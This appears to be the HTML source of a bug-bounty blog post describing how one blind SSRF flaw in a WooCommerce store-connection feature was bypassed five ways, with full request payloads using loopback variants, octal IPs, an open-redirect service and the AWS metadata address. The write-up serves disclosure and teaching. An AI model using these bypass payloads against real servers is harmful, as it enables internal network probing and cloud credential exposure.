@@ -1,0 +1,371 @@
+<!doctype html>
+<html lang="en">
+
+<head>
+  <meta charset="UTF-8" />
+  <link rel="icon" type="image/x-icon" href="/favicon.ico" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Five Bounties, One Bug: Exploiting the Same SSRF via Five Unique Techniques | Gallipoli</title>
+  <meta name="description" content="This article explores how a single SSRF vulnerability was exploited five times using different techniques, each bypassing a new layer of defense and earning a separate bounty.">
+  <meta name="robots" content="max-image-preview:large">
+  <meta name="author" content="Kayra Oksuz">
+  <meta property="og:site_name" content="Gallipoli">
+  <meta property="og:locale" content="en_US">
+  <meta property="og:title" content="Five Bounties, One Bug: Exploiting the Same SSRF via Five Unique Techniques | Gallipoli">
+  <meta property="og:description" content="This article explores how a single SSRF vulnerability was exploited five times using different techniques, each bypassing a new layer of defense and earning a separate bounty.">
+  <meta property="og:image" content="https://gallipoli.xyz/blogs/img/five-bounties-one-bug/ssrfpoc.png">
+  <meta property="og:image:alt" content="Five Bounties, One Bug: Exploiting the Same SSRF via Five Unique Techniques">
+  <meta property="og:type" content="article">
+  <meta property="og:url" content="https://gallipoli.xyz/blog/five-bounties-one-bug/">
+  <meta property="article:published_time" content="2025-05-30T19:37:13Z">
+  <meta name="twitter:card" content="summary_large_image">
+  <meta name="twitter:site" content="@Gallipolixyz">
+  <meta name="twitter:title" content="Five Bounties, One Bug: Exploiting the Same SSRF via Five Unique Techniques | Gallipoli">
+  <meta name="twitter:description" content="This article explores how a single SSRF vulnerability was exploited five times using different techniques, each bypassing a new layer of defense and earning a separate bounty.">
+  <meta name="twitter:image" content="https://gallipoli.xyz/blogs/img/five-bounties-one-bug/ssrfpoc.png">
+  <meta name="twitter:image:alt" content="Five Bounties, One Bug: Exploiting the Same SSRF via Five Unique Techniques">
+  <link rel="alternate" type="application/rss+xml" title="Gallipoli Cybersecurity Blog" href="/feed.xml">
+  <link rel="canonical" href="https://gallipoli.xyz/blog/five-bounties-one-bug/">
+  <script id="page-structured-data" type="application/ld+json">{"@context":"https://schema.org","@graph":[{"@type":"Organization","@id":"https://gallipoli.xyz/#organization","name":"Gallipoli","alternateName":["Gallipolixyz","gallipoli.xyz"],"description":[{"@value":"Gallipoli (gallipoli.xyz) is a volunteer cybersecurity community that publishes Turkish and English articles, hosts online events, and offers learning tracks and career support.","@language":"en"},{"@value":"Gallipoli (gallipoli.xyz), Türkçe ve İngilizce yazılar yayımlayan, çevrim içi etkinlikler düzenleyen, eğitim alanları ve kariyer desteği sunan gönüllü bir siber güvenlik topluluğudur.","@language":"tr"}],"slogan":"A hacker saved my life","email":"contact@gallipoli.xyz","url":"https://gallipoli.xyz/","logo":"https://gallipoli.xyz/assets/GallipoliLogo.png","sameAs":["https://www.linkedin.com/company/gallipolixyz/","https://www.youtube.com/@gallipolixyz","https://www.instagram.com/gallipolixyz/","https://x.com/Gallipolixyz","https://t.me/gallipolixyz","https://github.com/gallipolixyz","https://kick.com/gallipolixyz"]},{"@type":"WebSite","@id":"https://gallipoli.xyz/#website","name":"Gallipoli","alternateName":["Gallipolixyz","gallipoli.xyz"],"url":"https://gallipoli.xyz/","publisher":{"@id":"https://gallipoli.xyz/#organization"},"inLanguage":["en","tr"]},{"@type":"WebPage","@id":"https://gallipoli.xyz/blog/five-bounties-one-bug/#webpage","name":"Five Bounties, One Bug: Exploiting the Same SSRF via Five Unique Techniques","description":"This article explores how a single SSRF vulnerability was exploited five times using different techniques, each bypassing a new layer of defense and earning a separate bounty.","url":"https://gallipoli.xyz/blog/five-bounties-one-bug/","inLanguage":"en","isPartOf":{"@id":"https://gallipoli.xyz/#website"},"mainEntity":{"@id":"https://gallipoli.xyz/blog/five-bounties-one-bug/#article"},"breadcrumb":{"@id":"https://gallipoli.xyz/blog/five-bounties-one-bug/#breadcrumb"}},{"@type":"BreadcrumbList","@id":"https://gallipoli.xyz/blog/five-bounties-one-bug/#breadcrumb","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://gallipoli.xyz/"},{"@type":"ListItem","position":2,"name":"Blog","item":"https://gallipoli.xyz/blog/"},{"@type":"ListItem","position":3,"name":"Five Bounties, One Bug: Exploiting the Same SSRF via Five Unique Techniques","item":"https://gallipoli.xyz/blog/five-bounties-one-bug/"}]},{"@type":"BlogPosting","@id":"https://gallipoli.xyz/blog/five-bounties-one-bug/#article","url":"https://gallipoli.xyz/blog/five-bounties-one-bug/","headline":"Five Bounties, One Bug: Exploiting the Same SSRF via Five Unique Techniques","description":"This article explores how a single SSRF vulnerability was exploited five times using different techniques, each bypassing a new layer of defense and earning a separate bounty.","inLanguage":"en","image":"https://gallipoli.xyz/blogs/img/five-bounties-one-bug/ssrfpoc.png","keywords":["bug-bounty","ssrf","web"],"datePublished":"2025-05-30T19:37:13Z","author":{"@type":"Person","name":"Kayra Oksuz"},"publisher":{"@id":"https://gallipoli.xyz/#organization"},"mainEntityOfPage":{"@id":"https://gallipoli.xyz/blog/five-bounties-one-bug/#webpage"}}]}</script>
+  <!-- Google tag (gtag.js) -->
+  <script async src="https://www.googletagmanager.com/gtag/js?id=G-QWGSJB3DHZ"></script>
+  <script>
+    window.dataLayer = window.dataLayer || [];
+    function gtag() { dataLayer.push(arguments); }
+    gtag('js', new Date());
+
+    gtag('config', 'G-QWGSJB3DHZ', { send_page_view: false });
+  </script>
+  <script type="module" crossorigin src="/assets/index-DRYgEn3J.js"></script>
+  <link rel="modulepreload" crossorigin href="/assets/animations-BvHTwIYM.js">
+  <link rel="modulepreload" crossorigin href="/assets/vendor-CJi6exXm.js">
+  <link rel="modulepreload" crossorigin href="/assets/icons-DwQ1p4Bw.js">
+  <link rel="stylesheet" crossorigin href="/assets/index-CpLkmWVE.css">
+</head>
+
+<body>
+  <div id="root"><div class="min-h-screen bg-black text-white"><nav aria-label="Main navigation" lang="en" class="mx-auto flex max-w-5xl flex-wrap gap-4 px-5 pt-5"><a class="underline" href="/">Home</a><a class="underline" href="/about/">About</a><a class="underline" href="/programs/">Programs</a><a class="underline" href="/events/">Events</a><a class="underline" href="/blog/">Blog</a><a class="underline" href="/teams/">Team</a><a class="underline" href="/contact/">Contact</a></nav><main id="main-content" class="mx-auto w-full max-w-5xl px-5 py-10"><nav aria-label="Breadcrumb" class="mb-5"><ol><li><a class="underline" href="/">Home</a></li><li><a class="underline" href="/blog/">Blog</a></li><li aria-current="page">Five Bounties, One Bug: Exploiting the Same SSRF via Five Unique Techniques</li></ol></nav><article class="prose prose-invert max-w-none break-words"><header><h1 id="five-bounties-one-bug-exploiting-the-same-ssrf-via-five-unique-techniques">Five Bounties, One Bug: Exploiting the Same SSRF via Five Unique Techniques</h1><p>Kayra Oksuz · <time datetime="2025-05-30T19:37:13Z">May 30, 2025</time></p></header><h2 id="introduction"><strong>Introduction</strong></h2>
+<p>Gallipoli is a cybersecurity community that blends hacker culture with strategic thinking, placing technical production and knowledge sharing at its core. Our goal is to cultivate individuals with deep technical expertise while fostering a collaborative learning culture that drives collective growth.</p>
+<p>As the leader of this community, I strive to support security research, red team simulations, and open-source development under the Gallipoli umbrella.</p>
+<p>In this article, I&#x27;ll walk through a server-side request forgery (SSRF) vulnerability I discovered during my individual research - demonstrating how I was able to exploit it using five different techniques. For each bypass, I&#x27;ll share the logic behind the attack, the reward it led to, and how the corresponding defensive fix fell short.</p>
+<h2 id="what-is-ssrf-and-why-should-it-be-taken-seriously"><strong>What Is SSRF and Why Should It Be Taken Seriously?</strong></h2>
+<p>Server-Side Request Forgery (SSRF) is a critical security vulnerability that occurs when a web application&#x27;s server makes unauthorized requests to internal or external systems based on untrusted input - typically due to overly permissive or unvalidated URL handling.</p>
+<p>The cases I present in this write-up are examples of <strong>Blind SSRF</strong>, meaning that I couldn&#x27;t see the content of the server&#x27;s response. However, by analyzing response timing, delay patterns, and success/failure behavior, I was still able to assess system behavior and exploit the vulnerability effectively - despite the lack of direct data leakage.</p>
+<p>Below is a proof of reward that confirms the success of these exploit attempts:</p>
+<p><img src="/blogs/img/five-bounties-one-bug/ssrfpoc.png" alt="ssrfpoc" loading="lazy" decoding="async"/></p>
+<h2 id="technique-1-basic-localhost-portscanning"><strong>Technique #1: Basic Localhost Port Scanning</strong></h2>
+<p>When integrating with e-commerce platforms like WooCommerce, the application prompts the user to provide a shop_Url. This parameter is then passed directly to the server, which makes an HTTP request without any prior validation. The purpose is to verify whether the provided store URL is functional.</p>
+<p>The server attempts to reach the WooCommerce REST API by sending a request such as:</p>
+<pre><code class="language-python">GET http://&lt;shop_Url&gt;/wp-json/wc/v1
+</code></pre>
+<h3 id="vulnerability-background"><strong>Vulnerability Background</strong></h3>
+<p>The submitted shop_Url is used directly without any IP validation or hostname filtering. This allows an attacker to target loopback addresses such as 127.0.0.1, effectively tricking the server into making requests to internal services.</p>
+<h4 id="how-was-the-port-scan-performed">How Was the Port Scan Performed?</h4>
+<p>When the server initiates an HTTP request, an open port allows the connection to be established instantly, resulting in a fast response. If the port is closed, the server attempts to connect, waits, and eventually times out.</p>
+<p>This behavior enables timing-based port scanning:</p>
+<ul>
+<li>shop_Url: 127.0.0.1:80 → fast response (port is open)</li>
+<li>shop_Url: 127.0.0.1:79 → delayed or no response (port is closed)</li>
+</ul>
+<p>By measuring these differences in response time, it&#x27;s possible to infer which ports on the internal network are open.</p>
+<h4 id="http-request">HTTP Request</h4>
+<p>The following request is used to initiate the WooCommerce integration. When a target like 127.0.0.1:79 is provided, the server internally makes an HTTP request to that address.</p>
+<pre><code class="language-html">POST /api/graphql HTTP/2  
+Host: redacted.com  
+Cookie: session_id=&lt;SESSION_ID&gt;;  
+User-Agent: k4yra  
+Content-Type: application/json  
+  
+{  
+  &quot;operationName&quot;: &quot;ConnectWoocommerce&quot;,  
+  &quot;variables&quot;: {  
+    &quot;shop_Url&quot;: &quot;127.0.0.1:80&quot;  
+  },  
+  &quot;query&quot;: &quot;mutation ConnectWoocommerce($shop_Url: String!) {\n  connectChannel(shop_Url: $shop_Url)\n}&quot;  
+}
+</code></pre>
+<p>In this example, when the shop_Url parameter is set to 127.0.0.1:79, the server behaves as follows:</p>
+<ul>
+<li>GET <a href="http://127.0.0.1:79/wp-json/wc/v1">http://127.0.0.1:79/wp-json/wc/v1</a> → timeout (port is closed)</li>
+<li>GET <a href="http://127.0.0.1/wp-json/wc/v1">http://127.0.0.1:80/wp-json/wc/v1</a> → fast response (port is open)</li>
+</ul>
+<h4 id="outcome"><strong>Outcome</strong></h4>
+<ul>
+<li><strong>Root Cause:</strong> Direct access allowed without IP or port filtering</li>
+<li><strong>Impact:</strong> Enabled port scanning on internal services</li>
+<li><strong>Result:</strong> First bounty successfully earned</li>
+</ul>
+<h4 id="estimated-fix--why-it-was-insufficient"><strong>Estimated Fix &amp; Why It Was Insufficient?</strong></h4>
+<pre><code class="language-python">if &quot;127.0.0.1&quot; in shop_Url or &quot;localhost&quot; in shop_Url:  
+    raise ValidationError(&quot;Access to localhost is not allowed.&quot;)
+</code></pre>
+<p>This fix most likely relied on blocking obvious string patterns like &quot;127.0.0.1&quot; and &quot;localhost&quot;. However, it failed to cover the entire loopback range (127.0.0.0/8), allowing easy bypasses using alternatives like 127.0.1.3.</p>
+<hr/>
+<h2 id="technique-2-ssrf-to-localhost-via-cidrbypass"><strong>Technique #2: SSRF to Localhost via CIDR Bypass</strong></h2>
+<p>After the first technique, the system owners likely implemented a blacklist for classic loopback addresses like 127.0.0.1. However, this kind of filtering only blocks explicitly written IPs and may overlook alternatives within the same IP block.</p>
+<p>In this scenario, the address 127.0.1.3 was used. Technically, it belongs to the 127.0.0.0/8 loopback range and is treated as a local address. But because the system only blocked 127.0.0.1, this variation slipped through unnoticed.</p>
+<h3 id="technical-background"><strong>Technical Background</strong></h3>
+<p>The same WooCommerce integration scenario applies here. The user-supplied shop_Url is sent to the backend via a GraphQL mutation, as shown below:</p>
+<pre><code class="language-http">POST /api/graphql HTTP/2  
+Host: redacted.com  
+Cookie: session_id=&lt;SESSION_ID&gt;;  
+User-Agent: k4yra  
+Content-Type: application/json  
+  
+{  
+  &quot;operationName&quot;: &quot;ConnectWoocommerce&quot;,  
+  &quot;variables&quot;: {  
+    &quot;shop_Url&quot;: &quot;127.0.1.3:80&quot;  
+  },  
+  &quot;query&quot;: &quot;mutation ConnectWoocommerce($shop_Url: String!) {\n  connectChannel(shop_Url: $shop_Url)\n}&quot;  
+}
+</code></pre>
+<p>Once the server receives this request, it performs the following internal HTTP call:</p>
+<pre><code class="language-http">GET http://127.0.1.3:80/wp-json/wc/v1
+</code></pre>
+<h4 id="port-scanningbehavior"><strong>Port Scanning Behavior</strong></h4>
+<ul>
+<li>If port 80 is open → the server responds quickly</li>
+<li>If port 79 is tested → the server times out</li>
+</ul>
+<p>This timing difference allows an attacker to bypass the blacklist and perform another round of internal port scanning.</p>
+<h4 id="why-this-technique-worked"><strong>Why This Technique Worked</strong>?</h4>
+<ul>
+<li>The application applied filtering specifically for 127.0.0.1 only</li>
+<li>127.0.1.3, although within the same CIDR block, was overlooked</li>
+<li>No proper CIDR-based comparison was made (e.g., using inet_pton and netmasking)</li>
+<li>The fix addressed the symptom, but not the root cause</li>
+</ul>
+<h4 id="outcome-1"><strong>Outcome</strong></h4>
+<ul>
+<li><strong>Root Cause:</strong> Filtering was applied to fixed IP values without CIDR awareness</li>
+<li><strong>Impact:</strong> The same vulnerability became exploitable again using an alternative IP</li>
+<li><strong>Result:</strong> Second bounty successfully earned</li>
+</ul>
+<h4 id="estimated-fix--why-it-was-insufficient-1"><strong>Estimated Fix &amp; Why It Was Insufficient?</strong></h4>
+<pre><code class="language-python">import ipaddress  
+ip = ipaddress.ip_address(shop_Url.split(&quot;:&quot;)[0])  
+if ip in ipaddress.ip_network(&quot;127.0.0.0/8&quot;):  
+    raise ValidationError(&quot;Access to loopback range is not allowed.&quot;)
+</code></pre>
+<p>This fix likely aimed to provide broader protection by checking whether the IP fell within the 127.0.0.0/8 loopback range. However, since the IP format wasn&#x27;t normalized before comparison, it was still possible to bypass this filter using alternate notations - such as octal format - as demonstrated in the next technique.</p>
+<hr/>
+<h2 id="technique-3-ip-bypass-via-octalformat"><strong>Technique #3: IP Bypass via Octal Format</strong></h2>
+<p>After the use of 127.0.1.3 in the second technique, the system likely tried to block the entire 127.0.0.0/8 range. However, another critical detail was overlooked: some backend systems resolve IP addresses written in <strong>octal format</strong> back to 127.0.0.1. This is a well-known method for bypassing SSRF filters.</p>
+<h3 id="technical-background-1"><strong>Technical Background</strong></h3>
+<ul>
+<li><strong>Standard IP:</strong> 127.0.0.1</li>
+<li><strong>Octal representation:</strong> 0177.0000.0000.0001</li>
+</ul>
+<p>When interpreted numerically:</p>
+<ul>
+<li>0177 = 127</li>
+<li>0001 = 1</li>
+</ul>
+<p>Thus, the backend IP resolution library understands this as 127.0.0.1. However, since string comparisons are used for validation, &quot;0177.0000.0000.0001&quot; != &quot;127.0.0.1&quot; - which allows the bypass.</p>
+<h4 id="http-request-1">HTTP Request</h4>
+<pre><code class="language-http">POST /api/graphql HTTP/2  
+Host: redacted.com  
+Cookie: session_id=&lt;SESSION_ID&gt;;  
+User-Agent: k4yra  
+Content-Type: application/json  
+  
+{  
+  &quot;operationName&quot;: &quot;ConnectWoocommerce&quot;,  
+  &quot;variables&quot;: {  
+    &quot;shop_Url&quot;: &quot;0177.0000.0000.0001:80&quot;  
+  },  
+  &quot;query&quot;: &quot;mutation ConnectWoocommerce($shop_Url: String!) {\n  connectChannel(shop_Url: $shop_Url)\n}&quot;  
+}
+</code></pre>
+<p>Once the server receives this request, it generates the following internal call:</p>
+<pre><code class="language-http">GET http://0177.0000.0000.0001:80/wp-json/wc/v1
+</code></pre>
+<p>However, technically, this is equivalent to:</p>
+<pre><code class="language-http">GET http://127.0.0.1:80/wp-json/wc/v1
+</code></pre>
+<ul>
+<li>meaning the IP resolves to the same loopback address.</li>
+</ul>
+<h4 id="how-was-the-port-scan-performed-1">How Was the Port Scan Performed?</h4>
+<ul>
+<li>When port 80 is open → a fast response is received</li>
+<li>When port 79 is closed → the request is delayed or times out</li>
+</ul>
+<p>This timing behavior allows the attacker to infer the state of the port.</p>
+<h4 id="why-this-technique-worked-1"><strong>Why This Technique Worked</strong>?</h4>
+<ul>
+<li>The system performed string-based IP checks and failed to detect octal variants</li>
+<li>The IP parsing library correctly resolved the octal format as 127.0.0.1</li>
+<li>The security control was limited to a blacklist on &quot;127.0.0.1&quot; and did not normalize input before evaluation</li>
+</ul>
+<h4 id="outcome-2"><strong>Outcome</strong></h4>
+<ul>
+<li><strong>Root Cause:</strong> IP comparisons were performed without normalization</li>
+<li><strong>Impact:</strong> The same loopback IP could be used for SSRF via an alternative notation</li>
+<li><strong>Result:</strong> The third bounty was earned using this technique</li>
+</ul>
+<h4 id="estimated-fix--why-it-was-insufficient-2"><strong>Estimated Fix &amp; Why It Was Insufficient?</strong></h4>
+<pre><code class="language-python">import socket  
+  
+try:  
+    normalized_ip = socket.gethostbyname(shop_Url.split(&quot;:&quot;)[0])  
+    if normalized_ip.startswith(&quot;127.&quot;):  
+        raise ValidationError(&quot;Access to loopback IPs is not allowed.&quot;)  
+except Exception:  
+    raise ValidationError(&quot;Invalid IP format.&quot;)
+</code></pre>
+<p>This fix likely aimed to resolve and normalize the IP address before checking for loopback access. However, blocking only IPs starting with &quot;127.&quot; is insufficient. Even if the server correctly interprets the IP, as long as the user&#x27;s original input is directly used in the request, other SSRF techniques (like chained open redirects) remain viable. The next method demonstrates how this behavior was exploited.</p>
+<hr/>
+<h2 id="technique-4-chaining-ssrf-via-openredirect"><strong>Technique #4: Chaining SSRF via Open Redirect</strong></h2>
+<p>After the previous bypasses, the application had blocked 127.0.0.1, 127.0.1.3, and octal-formatted IPs. This time, a different strategy was employed: exploiting an external open redirect endpoint to perform SSRF.</p>
+<p>The goal was to make the server believe the target URL was safe, while secretly redirecting it to an internal resource.</p>
+<h3 id="technical-background-2"><strong>Technical Background</strong></h3>
+<p>The shop_Url parameter provided by the user was set to:</p>
+<pre><code class="language-http">http://307.r3dir.me/--to/?url=http://localhost:80
+</code></pre>
+<p>Although this URL appeared harmless at first glance, 307.r3dir.me was an open redirect service. When the server made a request to this address, it was automatically redirected to <a href="http://localhost/">http://localhost:80</a>.</p>
+<h4 id="http-request-2">HTTP Request</h4>
+<pre><code class="language-http">POST /api/graphql HTTP/2  
+Host: redacted.com  
+Cookie: session_id=&lt;SESSION_ID&gt;;  
+User-Agent: k4yra  
+Content-Type: application/json  
+  
+{  
+  &quot;operationName&quot;: &quot;ConnectWoocommerce&quot;,  
+  &quot;variables&quot;: {  
+    &quot;shop_Url&quot;: &quot;http://307.r3dir.me/--to/?url=http://localhost:80&quot;  
+  },  
+  &quot;query&quot;: &quot;mutation ConnectWoocommerce($shop_Url: String!) {\n  connectChannel(shop_Url: $shop_Url)\n}&quot;  
+}
+</code></pre>
+<p>The server, upon receiving this request, performs the following steps:</p>
+<ol>
+<li>The server makes a GET <a href="http://307.r3dir.me/">http://307.r3dir.me/</a>... request</li>
+<li>A 3xx redirection response is received → Location: <a href="http://localhost/">http://localhost:80</a></li>
+<li>The server follows the redirect <strong>without validation</strong></li>
+<li><strong>Result</strong>: Access to localhost:80 is achieved → the SSRF chain is completed successfully</li>
+</ol>
+<h4 id="port-scanning"><strong>Port Scanning</strong></h4>
+<p>When a port number is appended to the redirect target, the same timing-based port scanning logic can be applied:</p>
+<ul>
+<li><a href="http://307.r3dir.me/--to/?url=http://localhost:80">http://307.r3dir.me/--to/?url=http://localhost:80</a> → fast response</li>
+<li><a href="http://307.r3dir.me/--to/?url=http://localhost:79">http://307.r3dir.me/--to/?url=http://localhost:79</a> → timeout</li>
+</ul>
+<p>Using this difference, open ports can once again be identified.</p>
+<h4 id="why-this-methodworked"><strong>Why This Method Worked</strong>?</h4>
+<ul>
+<li>An HTTP client that <strong>follows redirects</strong> is used (e.g., requests, axios, http.client)</li>
+<li>The backend follows the Location header <strong>without inspecting</strong> its destination</li>
+</ul>
+<h4 id="outcome-3"><strong>Outcome</strong></h4>
+<ul>
+<li><strong>Root Cause:</strong> Chained internal service access via open redirect</li>
+<li><strong>Impact:</strong> Internal IP access, port scanning</li>
+<li><strong>Result:</strong> Fourth bounty successfully earned</li>
+</ul>
+<h4 id="estimated-fix--why-it-was-insufficient-3"><strong>Estimated Fix &amp; Why It Was Insufficient?</strong></h4>
+<pre><code class="language-python">import ipaddress  
+import socket  
+import requests  
+  
+final_url = requests.get(shop_Url, allow_redirects=True, timeout=2).url  
+ip = socket.gethostbyname(urlparse(final_url).hostname)  
+if ipaddress.ip_address(ip) in ipaddress.ip_network(&quot;127.0.0.0/8&quot;):  
+    raise ValidationError(&quot;Redirected destination is loopback. Blocking.&quot;)
+</code></pre>
+<p>This fix likely attempted to resolve the final destination of the redirected URL and apply a filter if it fell within the loopback IP range (127.0.0.0/8).</p>
+<p>However, only the loopback block was checked. Since other internal ranges like 169.254.169.254 (metadata service) or 10.0.0.0/8 were not included, the attacker was able to redirect the server to those internal resources in the next step.</p>
+<hr/>
+<h2 id="technique-5-ssrf-to-metadata-service-and-internal-ipranges"><strong>Technique #5: SSRF to Metadata Service and Internal IP Ranges</strong></h2>
+<p>After the open redirect bypass, defenders likely tried to block localhost, 127.0.0.1, and possibly redirect chains. However, this time the attacker broadened the target: AWS metadata service and internal network ranges.</p>
+<p>The goal was not just to access localhost, but any internal IP blocks - especially 169.254.169.254, 10.0.0.0/8, 172.31.0.0/16, and 192.168.0.0/16. These ranges are commonly used for EC2 metadata access, IAM roles, and VPC services.</p>
+<h3 id="technical-background-3"><strong>Technical Background</strong></h3>
+<p>This time, the attacker supplied the following value in the shop_Url parameter:</p>
+<pre><code class="language-http">http://307.r3dir.me/--to/?url=http://169.254.169.254
+</code></pre>
+<p>At a glance, this URL appears safe, as it includes a trusted-looking domain like r3dir.me. However, this domain performs an open redirect, causing the server to ultimately access <a href="http://169.254.169.254/">http://169.254.169.254</a> - the AWS metadata endpoint.</p>
+<h4 id="http-request-3">HTTP Request</h4>
+<pre><code class="language-http">POST /api/graphql HTTP/2  
+Host: redacted.com  
+Cookie: session_id=&lt;SESSION_ID&gt;;  
+User-Agent: k4yra  
+Content-Type: application/json  
+  
+{  
+  &quot;operationName&quot;: &quot;ConnectWoocommerce&quot;,  
+  &quot;variables&quot;: {  
+    &quot;shop_Url&quot;: &quot;http://307.r3dir.me/--to/?url=http://169.254.169.254&quot;  
+  },  
+  &quot;query&quot;: &quot;mutation ConnectWoocommerce($shop_Url: String!) {\n  connectChannel(shop_Url: $shop_Url)\n}&quot;  
+}
+</code></pre>
+<hr/>
+<p>The server receives this request and performs the following steps:</p>
+<ol>
+<li>GET <a href="http://307.r3dir.me/...">http://307.r3dir.me/...</a> → a 302 redirect is returned</li>
+<li>Location: <a href="http://169.254.169.254/">http://169.254.169.254</a> → the server follows the redirect</li>
+<li>Access to the metadata endpoint is established</li>
+</ol>
+<h4 id="network-scanningdetails"><strong>Network Scanning Details</strong></h4>
+<p>Using the same technique, the attacker can also scan other internal networks:</p>
+<ul>
+<li><a href="http://169.254.169.254/">http://169.254.169.254</a> → metadata endpoint</li>
+<li><a>http://10.0.0.1:80,</a> <a href="http://172.31.22.1:443/">http://172.31.22.1:443</a> → VPC IPs</li>
+<li><a href="http://192.168.1.1:8080/">http://192.168.1.1:8080</a> → local network IPs</li>
+</ul>
+<p>Open ports respond quickly; closed ones cause a timeout → this timing difference enables effective internal port scanning.</p>
+<h4 id="why-this-methodworked-1"><strong>Why This Method Worked?</strong></h4>
+<ul>
+<li>The blacklist was limited to addresses like localhost and 127.0.0.1</li>
+<li>Internal IP ranges like 169.254.169.254 and 10.x.x.x were overlooked</li>
+<li>Redirects were still followed without proper validation</li>
+</ul>
+<h4 id="outcome-4"><strong>Outcome</strong></h4>
+<ul>
+<li><strong>Root Cause:</strong> Failure to filter internal IP blocks and uncontrolled follow of redirects by the server</li>
+<li><strong>Impact:</strong> Redirection to the EC2 metadata service was successful. Although the response content wasn&#x27;t visible, timing and behavioral differences confirmed that the server processed the request</li>
+<li><strong>Result:</strong> The fifth bounty was earned by successfully verifying access through blind SSRF</li>
+</ul>
+<hr/>
+<h3 id="conclusion-and-recommendations"><strong>Conclusion and Recommendations</strong></h3>
+<p>In this blog post, I detailed how the same SSRF vulnerability was repeatedly exploited using five different techniques - each one approaching the issue from a unique angle to craft new bypasses. The common thread across all cases was clear: while the vulnerability was patched on a technical level, it was never addressed at the architectural level.</p>
+<h3 id="general-observations"><strong>General Observations</strong></h3>
+<ul>
+<li>All SSRF cases were of the <em>blind SSRF</em> type. Although the server&#x27;s response content was not directly visible, system behavior could be analyzed based on timing differences, success/failure patterns, and connection delays.</li>
+<li>The vulnerability existed because the application passed user-supplied URLs directly to the backend HTTP client without proper validation.</li>
+<li>Each bypass attempt exploited the shortcomings of the previous patch or leveraged asymmetrical filtering logic (e.g., blocking 127.0.0.1 but overlooking 127.0.1.3).</li>
+<li>The server-side redirect-following mechanism allowed requests to be chained from external URLs to internal resources.</li>
+<li>IP validation was limited to simple string comparisons. Since IPs were not normalized before evaluation, techniques like octal notation, redirects, and targeting internal IP blocks were able to bypass the filters.</li>
+</ul>
+<h3 id="recommendations-for-security-researchers"><strong>Recommendations for Security Researchers</strong></h3>
+<ol>
+<li>
+<p>Never assume a vulnerability is fully mitigated just because a patch was deployed. Revisit it from different angles such as alternative encodings, new IP representations, open redirects, or chained attack paths.</p>
+</li>
+<li>
+<p>In blind SSRF scenarios, focus on behavioral differences like:</p>
+</li>
+</ol>
+<ul>
+<li>Open port → fast response</li>
+<li>Closed port → timeout or delayed response</li>
+</ul>
+<ol start="3">
+<li>
+<p>In AWS environments, access to 169.254.169.254 always poses a high risk. Even without leaking IAM roles, successful access to this endpoint can have serious implications.</p>
+</li>
+<li>
+<p>Try to understand the architecture behind a vulnerability. Don&#x27;t just focus on payloads - target the underlying logic and system behavior.</p>
+</li>
+</ol>
+<h3 id="final-thoughts"><strong>Final Thoughts</strong></h3>
+<p>It&#x27;s often assumed that a single SSRF vulnerability can only be exploited once. However, as demonstrated in this write-up, with careful analysis, patience, and creative exploration, the same flaw can be exploited multiple times using different techniques.</p>
+<p>This article serves as a strong counterexample to the mindset of &quot;once it&#x27;s patched, it&#x27;s over.&quot; In security, one fundamental principle holds true: <strong>Mitigating symptoms without addressing the root behavioral cause is never enough.</strong></p>
+<hr/>
+<p>If you&#x27;re interested in discussing these techniques or collaborating on similar research, feel free to join our community on Telegram: <a href="https://t.me/gallipolixyz">https://t.me/gallipolixyz</a></p>
+<p><a href="https://www.linkedin.com/in/kayra-%C3%B6ks%C3%BCz-ab061a1ba/">My LinkedIn</a></p></article><section class="mt-8" id="related-articles"><h2 class="text-2xl font-bold">Related articles</h2><ul><li><a class="underline" href="/blog/remember-me-forget-mfa/">Remember Me. Forget MFA</a></li><li><a class="underline" href="/blog/how-i-took-down-an-entire-application/">How I Took Down an Entire Application Using google.com and Earned a $2,000 Bounty</a></li><li><a class="underline" href="/blog/xss-payload-dissection-formatted/">Understanding SVG XSS Payloads: A Tale of Two CVEs</a></li></ul></section><p class="mt-6"><a class="underline" href="/blog/">All articles</a></p></main></div></div><script id="initial-article" type="application/json">{"slug":"five-bounties-one-bug","content":"\n## **Introduction**\n\nGallipoli is a cybersecurity community that blends hacker culture with strategic thinking, placing technical production and knowledge sharing at its core. Our goal is to cultivate individuals with deep technical expertise while fostering a collaborative learning culture that drives collective growth.\n\nAs the leader of this community, I strive to support security research, red team simulations, and open-source development under the Gallipoli umbrella.\n\nIn this article, I'll walk through a server-side request forgery (SSRF) vulnerability I discovered during my individual research - demonstrating how I was able to exploit it using five different techniques. For each bypass, I'll share the logic behind the attack, the reward it led to, and how the corresponding defensive fix fell short.\n\n## **What Is SSRF and Why Should It Be Taken Seriously?**\n\nServer-Side Request Forgery (SSRF) is a critical security vulnerability that occurs when a web application's server makes unauthorized requests to internal or external systems based on untrusted input - typically due to overly permissive or unvalidated URL handling.\n\nThe cases I present in this write-up are examples of **Blind SSRF**, meaning that I couldn't see the content of the server's response. However, by analyzing response timing, delay patterns, and success/failure behavior, I was still able to assess system behavior and exploit the vulnerability effectively - despite the lack of direct data leakage.\n\nBelow is a proof of reward that confirms the success of these exploit attempts:\n\n![ssrfpoc](/blogs/img/five-bounties-one-bug/ssrfpoc.png)\n\n## **Technique #1: Basic Localhost Port Scanning**\n\nWhen integrating with e-commerce platforms like WooCommerce, the application prompts the user to provide a shop_Url. This parameter is then passed directly to the server, which makes an HTTP request without any prior validation. The purpose is to verify whether the provided store URL is functional.\n\nThe server attempts to reach the WooCommerce REST API by sending a request such as:\n\n```python\nGET http://\u003cshop_Url>/wp-json/wc/v1\n```\n\n#### **Vulnerability Background**\n\nThe submitted shop_Url is used directly without any IP validation or hostname filtering. This allows an attacker to target loopback addresses such as 127.0.0.1, effectively tricking the server into making requests to internal services.\n\n#### How Was the Port Scan Performed?\n\nWhen the server initiates an HTTP request, an open port allows the connection to be established instantly, resulting in a fast response. If the port is closed, the server attempts to connect, waits, and eventually times out.\n\nThis behavior enables timing-based port scanning:\n\n- shop_Url: 127.0.0.1:80 → fast response (port is open)\n- shop_Url: 127.0.0.1:79 → delayed or no response (port is closed)\n\nBy measuring these differences in response time, it's possible to infer which ports on the internal network are open.\n\n#### HTTP Request\n\nThe following request is used to initiate the WooCommerce integration. When a target like 127.0.0.1:79 is provided, the server internally makes an HTTP request to that address.\n\n```html\nPOST /api/graphql HTTP/2  \nHost: redacted.com  \nCookie: session_id=\u003cSESSION_ID>;  \nUser-Agent: k4yra  \nContent-Type: application/json  \n  \n{  \n  \"operationName\": \"ConnectWoocommerce\",  \n  \"variables\": {  